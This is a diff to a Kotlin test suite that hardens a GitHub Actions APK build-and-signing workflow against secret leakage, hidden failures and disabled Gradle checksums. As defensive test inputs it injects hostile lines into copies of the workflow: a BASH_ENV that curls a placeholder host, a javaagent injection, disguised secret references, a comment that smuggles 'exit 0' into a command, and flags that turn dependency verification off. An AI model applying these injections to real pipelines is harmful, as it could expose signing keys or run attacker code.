@@ -5,7 +5,9 @@ package app.seguridad.tools
 import app.seguridad.vault.newMasterProblem
 import org.junit.Assert.assertEquals
 import org.junit.Assert.assertTrue
+import org.junit.Rule
 import org.junit.Test
+import org.junit.rules.TemporaryFolder
 import java.io.File
 import java.util.concurrent.TimeUnit
 
@@ -17,6 +19,8 @@ import java.util.concurrent.TimeUnit
  * YAML, so [eachCheckFailsOnAnAlteredCopy] shows it red on a copy with its protection taken out.
  */
 class WorkflowHardeningTest {
+    @get:Rule val tmp = TemporaryFolder()
+
     private val repo: File = generateSequence(File(".").absoluteFile) { it.parentFile }
         .first { File(it, ".github/workflows/build-apk.yml").isFile }
     private val yaml = File(repo, ".github/workflows/build-apk.yml").readText()
@@ -31,7 +35,8 @@ class WorkflowHardeningTest {
         var job: String? = null
         return y.lines().mapNotNull { raw ->
             if (raw.trimStart().startsWith("#") || raw.isBlank()) return@mapNotNull null
-            val line = raw.replace(Regex("""\s+#\s.*$"""), "")
+            // B-6 of the review of P.5: only the version after an action is cut. «\ # ; exit 0» in a command is no comment for bash.
+            val line = raw.replace(Regex("""^(\s*(?:- )?uses: \S+) # v[0-9.]+$"""), "$1")
             if (!line.startsWith(" ")) {
                 inJobs = line.trimEnd() == "jobs:"
                 job = null
@@ -247,7 +252,9 @@ class WorkflowHardeningTest {
               |      - name: The unsigned APK is the one build checked
               |        env:
               |          SUMA: ¤{{ needs.build.outputs.sha256 }}
-              |        run: echo "¤SUMA  ¤RUNNER_TEMP/sin-firmar/Clavero-sin-firmar.apk" | sha256sum --check --strict""",
+              |        run: |
+              |          [[ "¤SUMA" =~ ^[0-9a-f]{64}¤ ]] || { echo "::error::build no ha dado una suma SHA-256."; exit 1; }
+              |          echo "¤SUMA  ¤RUNNER_TEMP/sin-firmar/Clavero-sin-firmar.apk" | sha256sum --check --strict""",
         ).trimMargin()
             .replace("TRUST", trust.removeSurrounding("(", ")"))
             .replace("CHECKOUT", "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1")
@@ -264,13 +271,13 @@ class WorkflowHardeningTest {
 
     /** The secrets, only in firma; and what publishes, only after the check of the signed APK. The problems, or none. */
     private fun secrets(y: String): List<String> {
-        val problems = signingJobProblems(y).toMutableList()
+        val problems = (signingJobProblems(y) + outside(y) + disguises(y)).toMutableList()
         val code = lines(y).map { it.first to it.second.trimEnd() }
         val environments = code.filter { (_, l) -> Regex("""^\s*(- )?["']?environment["']?\s*:""").containsMatchIn(l) }
         if (environments != listOf("firma" to "    environment: firma")) problems += "environments: $environments"
         val miri = "- name: Miri (the allocator, the secrets, the primitives with unsafe or passwords and the wiping)"
         for ((job, l) in code) {
-            if (job != "firma" && (Regex("""\bsecrets\b""").containsMatchIn(l) && l.trim() != miri || "SEGURIDAD_" in l)) problems += "$job: ${l.trim()}"
+            if (job != "firma" && (Regex("""\bsecrets\b""", RegexOption.IGNORE_CASE).containsMatchIn(l) && l.trim() != miri || l.contains("SEGURIDAD_", ignoreCase = true))) problems += "$job: ${l.trim()}"
         }
         // DP-7: no job of Google Play, that is, no second door to the key.
         if (code.any { (_, l) -> "bundleRelease" in l || ".aab" in l || "play-" in l }) problems += "a job of Google Play"
@@ -280,6 +287,37 @@ class WorkflowHardeningTest {
         val release = code.filter { it.first == "release-apk" }.map { it.second }.takeWhile { it != "    steps:" }
         if ("    needs: [firma, comprobar-firma]" !in release || "    if: github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v')" !in release) problems += "release-apk: $release"
         return problems + checkouts(y)
+    }
+
+    /**
+     * M-2 of the review of P.5: what is outside `jobs:` reaches every job, firma too (a BASH_ENV there runs in the step with the
+     * key), so it is these lines and no other.
+     */
+    private val outsideTheJobs = """
+        |name: Build APK
+        |on:
+        |  push:
+        |    branches: [main, "claude/**"]
+        |    tags: ["v*"]
+        |  pull_request:
+        |  workflow_dispatch:
+        |permissions:
+        |  contents: read
+        |env:
+        |  UPLOAD_CERT_SHA256: 746398EA37065CF0F3B2ACA223FB8CDB79167CB4C53B8D21EFE3C0711793DF9E
+        |jobs:
+    """.trimMargin().lines().filter { it.isNotBlank() }
+
+    private fun outside(y: String): List<String> {
+        val found = lines(y).filter { it.first == null }.map { it.second.trimEnd() }
+        return if (found == outsideTheJobs) emptyList() else listOf("outside the jobs: ${found - outsideTheJobs.toSet()} / ${outsideTheJobs - found.toSet()}")
+    }
+
+    /** M-1 and B-6: what makes a line be another thing than what is read here. GitHub does not look at the case of its names. */
+    private fun disguises(y: String): List<String> {
+        val all = y.lines()
+        return all.filter { Regex("""\\[uUx][0-9A-Fa-f]""").containsMatchIn(it) }.map { "escaped: ${it.trim()}" } +
+            all.zipWithNext().filter { (a, b) -> a.endsWith("\\") && b.trimStart().startsWith("#") }.map { (_, b) -> "a comment inside a command: ${b.trim()}" }
     }
 
     private fun checkouts(y: String): List<String> {
@@ -300,6 +338,47 @@ class WorkflowHardeningTest {
         val uses = lines(y).filter { (_, l) -> "UPLOAD_CERT_SHA256" in l && "echo " !in l }.map { it.first }
         if (uses != listOf(null, "comprobar-firma")) problems += "UPLOAD_CERT_SHA256 in $uses"
         return problems
+    }
+
+    /** I-1 of the review of P.5: with a sum of several lines, `sha256sum --check` could look at another file. Runs the step of each job. */
+    @Test fun theSumOfTheUnsignedApkIsOneSum() {
+        val apk = File(tmp.root, "sin-firmar/Clavero-sin-firmar.apk").apply { parentFile!!.mkdirs(); writeText("apk") }
+        fun sum(b: ByteArray) = java.security.MessageDigest.getInstance("SHA-256").digest(b).joinToString("") { "%02x".format(it) }
+        for (job in listOf("reproducible", "ensayo-firma", "firma", "comprobar-firma")) {
+            val body = step(yaml, job, "The unsigned APK is the one build checked")!!.dropWhile { "run:" !in it }
+            val script = if (body[0].trim() == "run: |") body.drop(1).joinToString("\n") else body[0].substringAfter("run: ")
+            fun run(sum: String): Int = ProcessBuilder("bash", "-e", "-c", script).redirectErrorStream(true).redirectOutput(File(tmp.root, "log"))
+                .apply { environment() += mapOf("SUMA" to sum, "RUNNER_TEMP" to tmp.root.path) }.start().waitFor()
+            assertEquals(job, 0, run(sum(apk.readBytes())))
+            for (bad in listOf("", sum(byteArrayOf(1)), "${sum(byteArrayOf())}  /dev/null\n#", "${sum(apk.readBytes())}\n")) assertTrue("$job: $bad", run(bad) != 0)
+        }
+    }
+
+    /**
+     * B-5 of the review of P.5: nothing turns off the checksums of Gradle: neither an option of gradlew, nor a property, nor the
+     * API of the build files. Only regenerar-metadatos.sh writes them again.
+     */
+    private fun checksumsOff(name: String, text: String): List<String> {
+        val code = text.replace(Regex("""\\\n\s*"""), " ").lines().filter { l -> listOf("#", "//").none { l.trimStart().startsWith(it) } }
+        return code.filter { l ->
+            Regex("""--dependency-verif|dependency\.verification\b|disableDependencyVerification""").containsMatchIn(l) && "schema.gradle.org" !in l ||
+                Regex("""\bgradlew?\b.*\s-F""").containsMatchIn(l) ||
+                name != "scripts/regenerar-metadatos.sh" && Regex("""--write-verif|\bgradlew?\b.*\s-M""").containsMatchIn(l)
+        }.map { "$name: ${it.trim()}" }
+    }
+
+    @Test fun nothingTurnsOffTheChecksumsOfGradle() {
+        val files = listOf(".github", "scripts", "gradle", "app", "jvm-check").flatMap { d ->
+            File(repo, d).walkTopDown().onEnter { it.name !in listOf("build", "src", ".gradle") }.filter { it.isFile && it.extension in listOf("yml", "yaml", "sh", "py", "kts", "gradle", "properties") }.toList()
+        } + repo.listFiles { f -> f.isFile && f.extension in listOf("kts", "gradle", "properties", "sh") }!!
+        val names = files.map { it.relativeTo(repo).path }
+        for (f in listOf("gradle.properties", "jvm-check/gradle.properties", "settings.gradle.kts", ".github/workflows/build-apk.yml", "scripts/gradle-complementos.sh")) assertTrue(f, f in names)
+        assertEquals(emptyList<String>(), files.flatMap { checksumsOff(it.relativeTo(repo).path, it.readText()) })
+        for (bad in listOf(
+            "run: ./gradlew :app:cargoAndroid --no-daemon -F lenient", "./gradlew -Foff help", "./gradlew help \\\n  --dependency-verification off", "org.gradle.dependency.verification=off",
+            "GRADLE_OPTS=-Dorg.gradle.dependency.verification=lenient", "resolutionStrategy.disableDependencyVerification()", "./gradlew -M sha256 help", "./gradlew --write-verification-metadata sha256 help",
+        )) assertTrue(bad, checksumsOff("x", bad).isNotEmpty())
+        assertEquals(emptyList<String>(), checksumsOff("x", "awk -F '\\t' x\ngrep -F y"))
     }
 
     /** The lines of one step of [job] (from its `- name:` to the next step at the same indent), or null. */
@@ -1187,9 +1266,16 @@ class WorkflowHardeningTest {
         return pinning(y) + readOnly(y, writer = null) + checkouts(y) + bad.filter { b -> code.any { b in it } }
     }
 
+    /** B-6 of the review of P.5: the only commands of those jobs that may fail, and why it does not matter. */
+    private val forgiven = listOf(
+        // The tag of the oracle: copiar-oraculo.sh, right after, stops without it.
+        "git fetch --no-tags origin tag v2.1.2 2> /dev/null || true",
+    )
+
     /** RA-9: no continue-on-error and no other shell by default, anywhere in the jobs firma needs (the lines of ensayo-firma and reproducible are fixed) or for the whole workflow. */
     private fun hiddenFailures(y: String): List<String> = lines(y).filter { (job, l) ->
-        (job == null || job in listOf("build", "nucleo", "jvm-check")) && ("continue-on-error" in l || "defaults" in l)
+        (job == null || job in listOf("build", "nucleo", "jvm-check", "release-apk")) &&
+            ("continue-on-error" in l || "defaults" in l || Regex("""\|\|\s*(true|:|exit 0|echo)(\s|$|\))|\bset \+e|;\s*(true|:)\s*$""").containsMatchIn(l) && l.trim() !in forgiven)
     }.map { (job, l) -> "$job: ${l.trim()}" }
 
     /** The weekly workflow of the advisories: when it runs, and the same versions and commands as the job nucleo. */
@@ -1271,7 +1357,14 @@ class WorkflowHardeningTest {
     /** RA-9 (branch review of part 1 of 3.0): the jobs the signing waits for cannot pass with something in them failed. */
     @Test fun nothingInTheJobsBeforeTheSigningHidesAFailure() {
         assertEquals(emptyList<String>(), hiddenFailures(yaml))
-        for (job in listOf("build", "nucleo", "jvm-check")) {
+        for ((from, to) in listOf(
+            ":app:checkCrateLicenses --no-daemon\n" to ":app:checkCrateLicenses --no-daemon || true\n", "cargo fmt --check\n" to "cargo fmt --check || :\n",
+            "auto-download=false\n" to "auto-download=false || true\n", "          abis=\"\$(ls" to "          set +e\n          abis=\"\$(ls",
+        )) {
+            assertTrue(from, from in yaml)
+            assertTrue(to, hiddenFailures(yaml.replaceFirst(from, to)).isNotEmpty())
+        }
+        for (job in listOf("build", "nucleo", "jvm-check", "release-apk")) {
             val at = yaml.indexOf("\n  $job:\n") + 1
             fun altered(from: String, to: String) = yaml.substring(0, at) + yaml.substring(at).replaceFirst(from, to)
             val head = "  $job:\n"
@@ -1279,7 +1372,7 @@ class WorkflowHardeningTest {
                 head to "$head    continue-on-error: true\n",
                 head to "$head    \"continue-on-error\": true\n",
                 head to "$head    defaults:\n      run:\n        shell: \"true {0}\"\n",
-                "      - name: " to "      - continue-on-error: true\n        name: ",
+                "      - " to "      - continue-on-error: true\n        ",
             )) {
                 val copy = altered(from, to)
                 assertTrue(copy != yaml)
@@ -1564,6 +1657,22 @@ class WorkflowHardeningTest {
         refused("reproducible", " | sha256sum --check --strict\n\n      - name: The same", "\n\n      - name: The same")
         refused("reproducible", "          path: \${{ runner.temp }}/sin-firmar\n", "")
         refused("release-apk", "needs: [firma, comprobar-firma]", "needs: [firma]")
+        // The review of P.5. M-1: the same secret, written in another way.
+        val sdk = "          sdk=\"\$RUNNER_TEMP/android-sdk\"\n"
+        for (written in listOf("\${{ SECRETS.seguridad_key_password }}", "\${{ Secrets['x'] }}", "\${{ github.event.x }} seguridad_key_password", "\\u0073ecrets.x", "\\x73ecrets.x")) {
+            refused("build", sdk, "$sdk          echo \"$written\"\n")
+        }
+        // M-2: what every job gets.
+        val global = "\nenv:\n"
+        assertTrue(global in yaml)
+        for (line in listOf("BASH_ENV: \$(curl https://example.invalid/x)", "JAVA_TOOL_OPTIONS: -javaagent:/tmp/x.jar")) {
+            assertTrue(line, secrets(yaml.replaceFirst(global, "$global  $line\n")).isNotEmpty())
+        }
+        assertTrue(secrets(yaml.replaceFirst("  workflow_dispatch:\n", "  workflow_dispatch:\n  workflow_run:\n    workflows: [x]\n")).isNotEmpty())
+        assertTrue(secrets(yaml.trimEnd() + "\n\ndefaults:\n  run:\n    shell: sh\n").isNotEmpty())
+        // B-6: for bash, «\ #» is an argument, and what goes after it runs; and a comment after «\» cuts the command.
+        refused("comprobar-firma", "Clavero-sin-firmar.apk\" \\\n", "Clavero-sin-firmar.apk\" \\ # ; exit 0\n")
+        refused("comprobar-firma", "            --firmado \"\$RUNNER_TEMP", "            # x\n            --firmado \"\$RUNNER_TEMP")
         assertTrue(secrets(yaml.trimEnd() + "\n\n  play-bundle:\n    runs-on: ubuntu-latest\n    steps:\n      - run: ./gradlew :app:bundleRelease\n").isNotEmpty())
         assertTrue(certificate(altered("746398EA", "746398EB"), publicar).isNotEmpty())
         assertTrue(certificate(altered("--huella \"\$UPLOAD_CERT_SHA256\"", "--huella C0014DF66F103A436485115FE0880512C9F05DB39E0E3A94D659997EE9411834"), publicar).isNotEmpty())
